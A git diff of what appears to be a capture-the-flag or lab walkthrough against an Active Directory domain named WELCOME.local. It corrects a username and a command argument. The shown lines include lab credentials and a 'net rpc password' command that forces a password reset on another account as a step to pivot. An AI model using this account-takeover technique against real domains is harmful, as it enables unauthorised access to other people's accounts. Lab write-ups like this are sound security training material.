@@ -80,7 +80,7 @@ DOMAIN=WELCOME.local
 IP=10.0.30.53
 USER=a.harris
 PASS='Welcome2025!@'
-TUSER=l.park
+TUSER=i.park
 ### Pivot 
 
 ![](assets/Pasted%20image%2020261228204402.png)
@@ -88,7 +88,7 @@ TUSER=l.park
 #### Force Change Password
 
 ```
-net rpc password "$TUSER" "newP@ssword2022" -U "$DOMAIN"/"$USER"%"$PASS" -S "$DOMAIN$"
+net rpc password "$TUSER" "newP@ssword2022" -U "$DOMAIN"/"$USER"%"$PASS" -S "$DOMAIN"
 ```
 
 #### same attack mechod
@@ -96,7 +96,7 @@ net rpc password "$TUSER" "newP@ssword2022" -U "$DOMAIN"/"$USER"%"$PASS" -S "$DO
 
 DOMAIN=WELCOME.local
 IP=10.0.30.53
-USER=l.park
+USER=i.park
 PASS='newP@ssword2022'
 TUSER=svc_ca
 TUSER=svc_web
